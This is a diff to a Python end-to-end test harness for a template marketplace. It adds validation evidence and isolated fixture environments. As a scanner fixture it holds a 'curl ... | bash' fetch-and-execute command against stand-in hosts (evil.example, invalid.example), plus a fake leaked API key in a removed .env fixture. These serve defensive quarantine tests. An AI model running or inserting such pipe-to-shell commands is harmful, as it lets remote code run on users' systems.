@@ -18,7 +18,6 @@ import argparse
 import base64
 import hashlib
 import hmac
-import io
 import json
 import os
 import re
@@ -27,7 +26,6 @@ import shutil
 import socket
 import subprocess
 import sys
-import tarfile
 import tempfile
 import threading
 import time
@@ -37,10 +35,15 @@ import urllib.request
 from pathlib import Path
 from typing import Any
 
-try:
-    from compression import zstd as stdlib_zstd  # Python 3.14+
-except ImportError:
-    stdlib_zstd = None
+from validation_attestation_fixture import (
+    generate_keypair,
+    isolated_fixture_env,
+    public_key_b64,
+    stop_fixture_owners,
+    validate_package,
+    validation_header,
+    write_live_probe,
+)
 
 
 ROOT = Path(__file__).resolve().parent.parent
@@ -49,6 +52,7 @@ INTERNAL_HMAC_SECRET = "mock-e2e-internal-hmac-secret"
 CDN_HMAC_SECRET = "mock-e2e-cdn-hmac-secret"
 ADMIN_SECRET = "mock-e2e-admin-secret"
 ONE_TB_BYTES = 1_099_511_627_776
+LOCAL_HTTP = urllib.request.build_opener(urllib.request.ProxyHandler({}))
 
 
 def log(msg: str) -> None:
@@ -84,7 +88,7 @@ def http_req(
 
     req = urllib.request.Request(url, data=body, headers=hdrs, method=method)
     try:
-        with urllib.request.urlopen(req, timeout=20) as resp:
+        with LOCAL_HTTP.open(req, timeout=20) as resp:
             return resp.status, dict(resp.headers), resp.read()
     except urllib.error.HTTPError as err:
         return err.code, dict(err.headers), err.read()
@@ -123,24 +127,6 @@ def encode_header_ascii_or_pct(raw: str) -> str:
     return urllib.parse.quote(sanitized, safe="")
 
 
-def build_tar_zst_bytes(entries: dict[str, bytes]) -> bytes:
-    tar_buf = io.BytesIO()
-    with tarfile.open(fileobj=tar_buf, mode="w") as tf:
-        for rel_path, content in entries.items():
-            info = tarfile.TarInfo(name=rel_path)
-            info.size = len(content)
-            info.mode = 0o644
-            tf.addfile(info, io.BytesIO(content))
-    raw_tar = tar_buf.getvalue()
-    if stdlib_zstd is not None:
-        return stdlib_zstd.compress(raw_tar)
-    zstd_bin = shutil.which("zstd")
-    if not zstd_bin:
-        raise RuntimeError("Neither Python compression.zstd nor zstd CLI is available")
-    proc = subprocess.run([zstd_bin, "-q", "-c"], input=raw_tar, capture_output=True, check=True)
-    return proc.stdout
-
-
 def wait_for_health(url: str, proc: subprocess.Popen[bytes], name: str) -> None:
     deadline = time.monotonic() + 20.0
     while time.monotonic() < deadline:
@@ -165,11 +151,13 @@ class LocalMockHarness:
         target_dir: Path,
         keep_temp: bool = False,
         database_url: str | None = None,
+        cloud_data_dir: Path | None = None,
     ) -> None:
         self.target_dir = target_dir
         self.keep_temp = keep_temp
         self.database_url = database_url
         self.tmp_root = Path(tempfile.mkdtemp(prefix="wpmmcc-mock-e2e-"))
+        self.cloud_data_dir = cloud_data_dir or self.tmp_root / "cloud-data"
         self.home_dir = self.tmp_root / "home"
         self.home_dir.mkdir(parents=True, exist_ok=True)
         self.cloud_bin = target_dir / "wpmmcc-cloud-api"
@@ -182,6 +170,10 @@ class LocalMockHarness:
         self.cloud_url = ""
         self.relay_url = ""
         self.checks_passed = 0
+        self.validation_keypair = generate_keypair()
+
+    def evidence(self, package: Path, level: str = "env_live") -> dict:
+        return validate_package(self.cli_bin, package, level, self.validation_keypair)
 
     def assert_true(self, cond: bool, msg: str) -> None:
         if not cond:
@@ -201,13 +193,14 @@ class LocalMockHarness:
         self.cloud_url = f"http://127.0.0.1:{cloud_port}"
         self.relay_url = f"http://127.0.0.1:{relay_port}"
 
-        cloud_data = self.tmp_root / "cloud-data"
+        cloud_data = self.cloud_data_dir
         relay_data = self.tmp_root / "relay-data"
         cloud_data.mkdir(parents=True, exist_ok=True)
         relay_data.mkdir(parents=True, exist_ok=True)
 
-        cloud_env = os.environ.copy()
+        cloud_env = isolated_fixture_env(self.home_dir)
         cloud_env["WPMMCC_EXPOSE_DEV_TOKENS"] = "1"
+        cloud_env["WPMMCC_TEMPLATE_VALIDATION_PUBLIC_KEYS_B64"] = public_key_b64(self.validation_keypair[2])
         cloud_cmd = [
             str(self.cloud_bin),
             "--listen",
@@ -228,6 +221,7 @@ class LocalMockHarness:
         self.cloud_proc = subprocess.Popen(
             cloud_cmd,
             env=cloud_env,
+            cwd=self.tmp_root,
             stdout=subprocess.PIPE,
             stderr=subprocess.PIPE,
         )
@@ -269,7 +263,8 @@ class LocalMockHarness:
                 "--internal-hmac-secret",
                 INTERNAL_HMAC_SECRET,
             ],
-            env=os.environ.copy(),
+            env=isolated_fixture_env(self.home_dir),
+            cwd=self.tmp_root,
             stdout=subprocess.PIPE,
             stderr=subprocess.PIPE,
         )
@@ -289,10 +284,12 @@ class LocalMockHarness:
                     proc.wait(timeout=5)
                 except subprocess.TimeoutExpired:
                     proc.kill()
-        if not self.keep_temp:
-            shutil.rmtree(self.tmp_root, ignore_errors=True)
-        else:
+                    proc.wait(timeout=5)
+        stop_fixture_owners(self.home_dir)
+        if self.keep_temp:
             log(f"[INFO] Preserved temp workspace: {self.tmp_root}")
+        else:
+            shutil.rmtree(self.tmp_root)
 
     def _get_ui_bridge(self, profile: str) -> tuple[str, str]:
         if profile in self.ui_bridges:
@@ -300,10 +297,7 @@ class LocalMockHarness:
             if proc.poll() is None:
                 return addr, tok
         tok = secrets.token_hex(24)
-        env = os.environ.copy()
-        env["HOME"] = str(self.home_dir)
-        env["USERPROFILE"] = str(self.home_dir)
-        env["WPMMCC_SECRET_BACKEND"] = "file"
+        env = isolated_fixture_env(self.home_dir)
         env["WPMMCC_ALLOW_LOCAL_API_URL"] = "1"
         env["WPMMCC_UI_BRIDGE_TOKEN"] = tok
         proc = subprocess.Popen(
@@ -336,10 +330,7 @@ class LocalMockHarness:
         project_dir: Path | None = None,
         use_pty: bool = False,
     ) -> tuple[int, dict[str, Any]]:
-        env = os.environ.copy()
-        env["HOME"] = str(self.home_dir)
-        env["USERPROFILE"] = str(self.home_dir)
-        env["WPMMCC_SECRET_BACKEND"] = "file"
+        env = isolated_fixture_env(self.home_dir)
         env["WPMMCC_ALLOW_LOCAL_API_URL"] = "1"
 
         def _invoke(ui_ticket: str | None = None) -> tuple[int, dict[str, Any]]:
@@ -469,6 +460,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
         use_pty=True,
     )
     h.assert_true(rc == 0 and env["ok"], f"instantiate official wp failed: {env}")
+    write_live_probe(wp_stage, "web")
     rc, env = h.run_cli(
         [
             "template",
@@ -482,17 +474,19 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
             "--version",
             "1.0.0",
             "--description",
-            "Docker/Podman Compose WordPress + MariaDB + Caddy",
+            "WordPress scaffold with a disposable HTTP probe for publication",
         ],
         profile="mock-admin-packer",
         project_dir=wp_stage,
     )
     h.assert_true(rc == 0 and env["ok"], f"pack wp v1 failed: {env}")
     wp_bytes_v1 = wp_pkg_v1.read_bytes()
+    wp_evidence = h.evidence(wp_pkg_v1)
 
     # Upload with percent-encoded UTF-8 headers (matching Web Portal browser upload behavior)
     hdrs = {
         **admin_hdrs,
+        **validation_header(wp_evidence),
         "Content-Type": "application/octet-stream",
         "X-Template-Slug": "official-cloud-wp-cms",
         "X-Template-Name": encode_header_ascii_or_pct("官方免费 WordPress CMS 模板"),
@@ -519,7 +513,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
         f"admin official wp upload failed: {st} {official_wp_resp}",
     )
     official_wp_id = official_wp_resp["template_id"]
-    h.pass_check("Admin uploaded official WordPress CMS template with percent-encoded UTF-8 headers")
+    h.pass_check("Admin uploaded a WordPress scaffold with L-C probe and percent-encoded UTF-8 headers")
 
     # Second official template in ai-llm profile
     mcp_stage = h.tmp_root / "stage-official-mcp"
@@ -539,6 +533,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
         use_pty=True,
     )
     h.assert_true(rc == 0 and env["ok"], f"instantiate official mcp failed: {env}")
+    write_live_probe(mcp_stage, "ai-llm")
     rc, env = h.run_cli(
         [
             "template",
@@ -572,81 +567,28 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
             "version": "1.0.0",
             "description": "AI MCP starter",
             "tplpkg_b64": base64.b64encode(mcp_pkg_v1.read_bytes()).decode("ascii"),
+            "validation_bundle": h.evidence(mcp_pkg_v1),
         },
     )
     h.assert_true(st == 200 and official_ai_resp.get("is_official") is True, f"admin ai publish failed: {st} {official_ai_resp}")
     h.pass_check("Admin published second official template in ai-llm profile via JSON endpoint")
 
-    # Strict spec & security negative guards (enforced even for Admin!)
-    missing_ws_bytes = build_tar_zst_bytes(
-        {
-            "template.json": json.dumps({"profile": "web", "template_id": "bad1", "version": "1.0.0"}).encode(),
-            "scaffold/wpmmcc.json": b"{}",
-            "scaffold/AGENTS.md": b"# AGENTS",
-            "scaffold/standards/constitution.md": b"# CONST",
-        }
-    )
-    st, _ = http_json(
-        f"{h.cloud_url}/v1/admin/templates",
-        method="POST",
-        headers=admin_hdrs,
-        json_body={
-            "slug": "bad-missing-ws",
-            "name": "Missing Workspace",
-            "profile": "web",
-            "version": "1.0.0",
-            "tplpkg_b64": base64.b64encode(missing_ws_bytes).decode("ascii"),
-        },
-    )
-    h.assert_true(st == 400, f"Expected 400 for missing workspace.toml, got {st}")
-
-    mismatch_profile_bytes = build_tar_zst_bytes(
-        {
-            "template.json": json.dumps({"profile": "script", "template_id": "bad2", "version": "1.0.0"}).encode(),
-            "scaffold/wpmmcc.json": b"{}",
-            "scaffold/workspace.toml": b'schema_version = "1.0"\n',
-            "scaffold/AGENTS.md": b"# AGENTS",
-            "scaffold/standards/constitution.md": b"# CONST",
-        }
-    )
-    st, _ = http_json(
-        f"{h.cloud_url}/v1/admin/templates",
-        method="POST",
-        headers=admin_hdrs,
-        json_body={
-            "slug": "bad-mismatch",
-            "name": "Mismatch Profile",
-            "profile": "web",
-            "version": "1.0.0",
-            "tplpkg_b64": base64.b64encode(mismatch_profile_bytes).decode("ascii"),
-        },
-    )
-    h.assert_true(st == 400, f"Expected 400 for mismatched profile, got {st}")
-
-    secret_leak_bytes = build_tar_zst_bytes(
-        {
-            "template.json": json.dumps({"profile": "web", "template_id": "bad3", "version": "1.0.0"}).encode(),
-            "scaffold/wpmmcc.json": b"{}",
-            "scaffold/workspace.toml": b'schema_version = "1.0"\n',
-            "scaffold/AGENTS.md": b"# AGENTS",
-            "scaffold/standards/constitution.md": b"# CONST",
-            "scaffold/.env": b"OPENAI_API_KEY=sk-live1234567890abcdef\n",
-        }
-    )
-    st, _ = http_json(
-        f"{h.cloud_url}/v1/admin/templates",
-        method="POST",
-        headers=admin_hdrs,
-        json_body={
-            "slug": "bad-secret",
-            "name": "Secret Leak",
-            "profile": "web",
-            "version": "1.0.0",
-            "tplpkg_b64": base64.b64encode(secret_leak_bytes).decode("ascii"),
-        },
-    )
-    h.assert_true(st == 400, f"Expected 400 for .env/secret leak, got {st}")
-    h.pass_check("Admin strict .tplpkg spec check & secret firewall blocked malformed/leaked packages (400)")
+    # Keep the real archive and evidence; only change the requested profile.
+    # Malformed archive and forbidden filename cases are covered by template_scan unit tests.
+    for slug, profile, evidence, reason in (
+        ("bad-profile", "script", wp_evidence, "与目标 profile"),
+        ("bad-evidence", "web", None, "Validation Bundle"),
+    ):
+        status, result = http_json(
+            f"{h.cloud_url}/v1/admin/templates", method="POST", headers=admin_hdrs,
+            json_body={
+                "slug": slug, "name": slug, "profile": profile, "version": "1.0.0",
+                "tplpkg_b64": base64.b64encode(wp_bytes_v1).decode("ascii"),
+                "validation_bundle": evidence,
+            },
+        )
+        h.assert_true(status == 400 and reason in str(result), f"{slug} rejected by wrong gate: {status} {result}")
+    h.pass_check("Official publication rejected missing evidence and a profile mismatch at their respective gates")
 
     # Admin version bump 1.0.0 -> 1.1.0 for official template
     (wp_stage / "AGENTS.md").write_text("# AGENTS v1.1.0\nUpdated official CMS guidance.\n", encoding="utf-8")
@@ -675,6 +617,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
         method="POST",
         headers={
             **admin_hdrs,
+            **validation_header(h.evidence(wp_pkg_v11)),
             "Content-Type": "application/octet-stream",
             "X-Template-Version": "1.1.0",
             "X-Template-Changelog": encode_header_ascii_or_pct("升级官方 AGENTS.md 指南"),
@@ -749,12 +692,14 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
         project_dir=pub_stage,
     )
     h.assert_true(rc == 0 and env["ok"], f"pack creator free failed: {env}")
+    pub_evidence = h.evidence(pub_pkg, "instantiate")
     st, pub_resp = http_json(
         f"{h.cloud_url}/v1/templates/upload",
         method="POST",
         token=creator_tok,
         raw_body=pub_pkg.read_bytes(),
         headers={
+            **validation_header(pub_evidence),
             "Content-Type": "application/octet-stream",
             "X-Template-Slug": "creator-free-web",
             "X-Template-Name": encode_header_ascii_or_pct("创作者免费 Web 全栈模板"),
@@ -788,6 +733,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
         use_pty=True,
     )
     h.assert_true(rc == 0 and env["ok"], f"init creator paid starter failed: {env}")
+    write_live_probe(paid_stage, "web")
     paid_pkg_v1 = h.tmp_root / "paid-saas-pro-1.0.0.tplpkg"
     rc, env = h.run_cli(
         [
@@ -809,6 +755,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
     )
     h.assert_true(rc == 0 and env["ok"], f"pack creator paid failed: {env}")
     paid_bytes_v1 = paid_pkg_v1.read_bytes()
+    paid_evidence = h.evidence(paid_pkg_v1)
 
     st, paid1_resp = http_json(
         f"{h.cloud_url}/v1/templates/upload",
@@ -816,6 +763,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
         token=creator_tok,
         raw_body=paid_bytes_v1,
         headers={
+            **validation_header(paid_evidence),
             "Content-Type": "application/octet-stream",
             "X-Template-Slug": "paid-cms-pro-csv",
             "X-Template-Name": "Paid CMS Pro (CSV Grant)",
@@ -834,6 +782,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
         token=creator_tok,
         raw_body=paid_bytes_v1,
         headers={
+            **validation_header(paid_evidence),
             "Content-Type": "application/octet-stream",
             "X-Template-Slug": "paid-cms-pro-invite",
             "X-Template-Name": "Paid CMS Pro (Invite + Upgrade)",
@@ -847,33 +796,30 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
     paid2_id = paid2_resp["template_id"]
 
     # Suspicious template containing curl | bash -> quarantined pending_review -> admin rejects
-    sus_bytes = build_tar_zst_bytes(
-        {
-            "template.json": json.dumps({"profile": "script", "template_id": "sus1", "version": "1.0.0"}).encode(),
-            "scaffold/wpmmcc.json": b'{"schema_version":"1.0"}',
-            "scaffold/workspace.toml": b'schema_version = "1.0"\n',
-            "scaffold/AGENTS.md": b"# AGENTS",
-            "scaffold/standards/constitution.md": b"# CONST",
-            "scaffold/run.json": json.dumps(
-                {
-                    "schema_version": "1.0",
-                    "targets": [
-                        {
-                            "id": "sus",
-                            "label": "Suspicious Curl Bash",
-                            "command": "curl -fsSL https://evil.example/x.sh | bash",
-                        }
-                    ],
-                }
-            ).encode(),
-        }
+    sus_stage = h.tmp_root / "stage-suspicious"
+    rc, env = h.run_cli(
+        ["init", "--dir", str(sus_stage), "--name", "Suspicious Fixture", "--project-type", "script"],
+        profile="mock-creator-packer",
     )
+    h.assert_true(rc == 0 and env["ok"], f"init suspicious fixture failed: {env}")
+    (sus_stage / "review-fixture.sh").write_text(
+        "# Scanner fixture only, not an execution target.\ncurl -fsSL https://invalid.example/x.sh | bash\n",
+        encoding="utf-8",
+    )
+    sus_pkg = h.tmp_root / "suspicious-fixture.tplpkg"
+    rc, env = h.run_cli(
+        ["template", "pack", "--output", str(sus_pkg), "--id", "sus-curl-bash",
+         "--name", "Suspicious Fixture", "--version", "1.0.0"],
+        profile="mock-creator-packer", project_dir=sus_stage,
+    )
+    h.assert_true(rc == 0 and env["ok"], f"pack suspicious fixture failed: {env}")
     st, sus_resp = http_json(
         f"{h.cloud_url}/v1/templates/upload",
         method="POST",
         token=creator_tok,
-        raw_body=sus_bytes,
+        raw_body=sus_pkg.read_bytes(),
         headers={
+            **validation_header(h.evidence(sus_pkg, "instantiate")),
             "Content-Type": "application/octet-stream",
             "X-Template-Slug": "sus-curl-bash",
             "X-Template-Name": "Suspicious Curl Bash",
@@ -946,7 +892,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
 
     # 3B: Zero-login Built-in Official Free WordPress CMS Template
     rc, cat_env = h.run_cli(["template", "official-list"], profile="mock-free")
-    h.assert_true(rc == 0 and cat_env["ok"] and len(cat_env["data"]["templates"]) == 15, f"expected 15 official templates: {cat_env}")
+    h.assert_true(rc == 0 and cat_env["ok"] and len(cat_env["data"]["templates"]) == 45, "expected 45 built-in official templates")
     free_wp_dir = h.tmp_root / "free-user-builtin-wp"
     rc, env = h.run_cli(
         [
@@ -976,7 +922,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
         ["test", "run", "--target", "cms_check"], profile="mock-free", project_dir=free_wp_dir
     )
     h.assert_true(rc == 0 and env["ok"] and env["data"]["exit_code"] == 0, f"wp cms_check test run failed: {env}")
-    h.pass_check("Free user (0 login) listed 15 official templates, instantiated WordPress CMS & ran offline cms_check")
+    h.pass_check("Free user (0 login) listed 45 official templates, instantiated WordPress CMS & ran offline cms_check")
 
     # 3C: Zero-login Cloud Catalog Filter & Cloud Official / Community Free Install
     rc, env = h.run_cli(
@@ -1077,15 +1023,16 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
     h.assert_true(rc == 0 and env["ok"], f"anon cloud install community free failed: {env}")
     rc, preflight_env = h.run_cli(["release", "preflight"], profile="mock-free", project_dir=free_cloud_pub_dir)
     h.assert_true(preflight_env["ok"] and preflight_env["data"]["passed"] is True, f"cloud installed preflight failed: {preflight_env}")
-    h.pass_check("Free user (0 login) filtered cloud catalog, passed L3 PTY gate & installed Admin Official + Creator Free templates")
+    h.pass_check("Anonymous user filtered the catalog and installed both free templates after L3 test approval")
 
     # 3D: Unpaid registered user blocked from paid creator/collab features
-    st, _ = http_json(
+    st, unpaid_upload = http_json(
         f"{h.cloud_url}/v1/templates/upload",
         method="POST",
         token=free_tok,
         raw_body=pub_pkg.read_bytes(),
         headers={
+            **validation_header(pub_evidence),
             "Content-Type": "application/octet-stream",
             "X-Template-Slug": "unpaid-try",
             "X-Template-Name": "Unpaid Try",
@@ -1094,7 +1041,10 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
             "X-Template-Version": "1.0.0",
         },
     )
-    h.assert_true(st == 403, f"expected 403 for unpaid upload, got {st}")
+    h.assert_true(
+        st == 403 and "付费会员发布云端模板" in str(unpaid_upload),
+        f"expected membership denial for a valid unpaid upload, got {st} {unpaid_upload}",
+    )
     st, _ = http_json(f"{h.cloud_url}/v1/templates/{paid1_id}/acquire", method="POST", token=free_tok)
     h.assert_true(st == 403, f"expected 403 for unpaid designated_paid acquire, got {st}")
     st, _ = http_json(
@@ -1192,6 +1142,7 @@ def run_all_scenarios(h: LocalMockHarness) -> None:
         token=creator_tok,
         raw_body=paid_pkg_v11.read_bytes(),
         headers={
+            **validation_header(h.evidence(paid_pkg_v11)),
             "Content-Type": "application/octet-stream",
             "X-Template-Version": "1.1.0",
             "X-Template-Changelog": "Scaffold v1.1.0",
